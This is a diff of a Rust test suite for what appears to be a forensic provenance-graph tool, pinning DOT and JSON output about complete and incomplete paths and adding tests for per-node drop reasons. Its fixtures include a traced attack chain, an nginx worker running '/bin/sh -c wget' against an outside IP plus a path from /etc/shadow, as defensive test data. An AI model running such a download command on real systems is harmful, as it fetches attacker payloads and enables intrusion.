@@ -401,7 +401,7 @@ fn the_whole_incomplete_negative_dot_is_pinned_byte_for_byte() {
             "digraph aetia {",
             "  rankdir=LR;",
             "  node [shape=box];",
-            "  label=\"no path from pid:100 to path:/tmp/island at or after 1970-01-01T00:00:00.000000000Z   from: 1 match   to: 1 match   INCOMPLETE: 1 expanded node had outbound edges dropped at ingest, so this absence is unproven\";",
+            "  label=\"no path from pid:100 to path:/tmp/island at or after 1970-01-01T00:00:00.000000000Z   from: 1 match   to: 1 match   complete: false   1 expanded node had outbound edges dropped at ingest, so this absence is unproven\";",
             "  labelloc=t;",
             "}",
         ])
@@ -423,10 +423,11 @@ fn the_whole_complete_negative_dot_is_pinned_byte_for_byte() {
             "digraph aetia {",
             "  rankdir=LR;",
             "  node [shape=box];",
-            "  label=\"no path from path:/etc/shadow to path:/tmp/vUgefal at or after 1970-01-01T00:00:00.000000000Z   from: 1 match   to: 1 match\";",
+            "  label=\"no path from path:/etc/shadow to path:/tmp/vUgefal at or after 1970-01-01T00:00:00.000000000Z   from: 1 match   to: 1 match   complete: true   no expanded node had outbound edges dropped at ingest, so this absence is proven\";",
             "  labelloc=t;",
             "}",
-        ])
+        ]),
+        "the picture affirms a proven absence too, and never by saying nothing"
     );
 }
 
@@ -447,7 +448,7 @@ fn the_whole_incomplete_route_dot_is_pinned_byte_for_byte() {
             "digraph aetia {",
             "  rankdir=LR;",
             "  node [shape=box];",
-            "  label=\"path   after: 1970-01-01T00:00:00.000000000Z   from: 1 match   to: 1 match   INCOMPLETE: 1 expanded node had outbound edges dropped at ingest, so a shorter route may exist that this graph cannot show\";",
+            "  label=\"path   after: 1970-01-01T00:00:00.000000000Z   from: 1 match   to: 1 match   complete: false   1 expanded node had outbound edges dropped at ingest, so a shorter route may exist that this graph cannot show\";",
             "  labelloc=t;",
             "  n0 [label=\"Process 100 start\", style=dashed, xlabel=\"severed frontier: an outbound edge of the start process was dropped\"];",
             "  n1 [label=\"File /tmp/mid\"];",
@@ -474,7 +475,7 @@ fn the_whole_complete_route_dot_is_pinned_byte_for_byte() {
             "digraph aetia {",
             "  rankdir=LR;",
             "  node [shape=box];",
-            "  label=\"path   after: 1970-01-01T00:00:00.000000000Z   from: 1 match   to: 1 match\";",
+            "  label=\"path   after: 1970-01-01T00:00:00.000000000Z   from: 1 match   to: 1 match   complete: true   no expanded node had outbound edges dropped at ingest, so no shorter route is hidden\";",
             "  labelloc=t;",
             "  n1 [label=\"Process 4721 nginx: worker process\"];",
             "  n2 [label=\"Process 4988 /bin/sh -c wget http://81.49.200.166/vUgefal\"];",
@@ -739,7 +740,7 @@ fn a_severed_node_off_the_route_is_in_the_label_and_not_drawn() {
             "digraph aetia {",
             "  rankdir=LR;",
             "  node [shape=box];",
-            "  label=\"path   after: 1970-01-01T00:00:00.000000000Z   from: 1 match   to: 1 match   INCOMPLETE: 1 expanded node had outbound edges dropped at ingest, so a shorter route may exist that this graph cannot show\";",
+            "  label=\"path   after: 1970-01-01T00:00:00.000000000Z   from: 1 match   to: 1 match   complete: false   1 expanded node had outbound edges dropped at ingest, so a shorter route may exist that this graph cannot show\";",
             "  labelloc=t;",
             "  n0 [label=\"Process 100 start\"];",
             "  n1 [label=\"File /tmp/step\"];",
@@ -751,4 +752,72 @@ fn a_severed_node_off_the_route_is_in_the_label_and_not_drawn() {
         "the severed /tmp/side is counted in the label and has no node line"
     );
     assert!(!out.contains("/tmp/side"), "{out}");
+}
+
+/// Each `severed` object carries ITS OWN node's drop reason, not the first
+/// severed node's reason repeated down the list.
+///
+/// Nothing else in the suite could tell those apart: four `path_severed_*`
+/// fixtures sever exactly one node, and `path_severed_ordered` and the
+/// `json-union` fixture above each sever two through a SINGLE `note_drop`, so
+/// both nodes read the same string and any node's reason satisfies every
+/// assertion. Appendix A tells an operator to read that reason to tell an
+/// expected gap from real damage, so a renderer that attached the wrong node's
+/// reason would point the investigation at the wrong telemetry record while the
+/// document still looked well-formed.
+#[test]
+fn each_severed_node_reports_its_own_drop_reason_in_json() {
+    let doc = path_document(
+        "json-two-reasons",
+        aetia_fixtures::path_severed_two_reasons(),
+        "pid:100",
+        "pid:101",
+    );
+    let r = &doc["results"][0];
+    assert_eq!(r["result"]["complete"], false);
+    assert_eq!(r["severed_at"], serde_json::json!([0, 1]));
+    assert_eq!(
+        r["severed"][0]["reason"],
+        serde_json::json!("an exec by the start process was never recorded"),
+        "node 0 is `start`"
+    );
+    assert_eq!(
+        r["severed"][1]["reason"],
+        serde_json::json!("a write by the mid process named a file no record defines"),
+        "node 1 is `mid`, and its reason is its own"
+    );
+    assert_ne!(
+        r["severed"][0]["reason"], r["severed"][1]["reason"],
+        "the fixture exists to make these differ"
+    );
+}
+
+/// The same per-node reason, in the third renderer: dot annotates each severed
+/// node ON THE ROUTE with its own reason, and both of these are on the route.
+#[test]
+fn each_severed_route_node_reports_its_own_drop_reason_in_dot() {
+    let out = path_out(
+        "dot-two-reasons",
+        aetia_fixtures::path_severed_two_reasons(),
+        "pid:100",
+        "pid:101",
+        Format::Dot,
+    );
+    assert_eq!(
+        out,
+        lines(&[
+            "digraph aetia {",
+            "  rankdir=LR;",
+            "  node [shape=box];",
+            "  label=\"path   after: 1970-01-01T00:00:00.000000000Z   from: 1 match   to: 1 match   complete: false   2 expanded nodes had outbound edges dropped at ingest, so a shorter route may exist that this graph cannot show\";",
+            "  labelloc=t;",
+            "  n0 [label=\"Process 100 start\", style=dashed, xlabel=\"severed frontier: an exec by the start process was never recorded\"];",
+            "  n1 [label=\"Process 102 mid\", style=dashed, xlabel=\"severed frontier: a write by the mid process named a file no record defines\"];",
+            "  n2 [label=\"Process 101 end\"];",
+            "  n0 -> n1 [label=\"Spawn\"];",
+            "  n1 -> n2 [label=\"Spawn\"];",
+            "}",
+        ]),
+        "two reasons, each on the node it belongs to"
+    );
 }
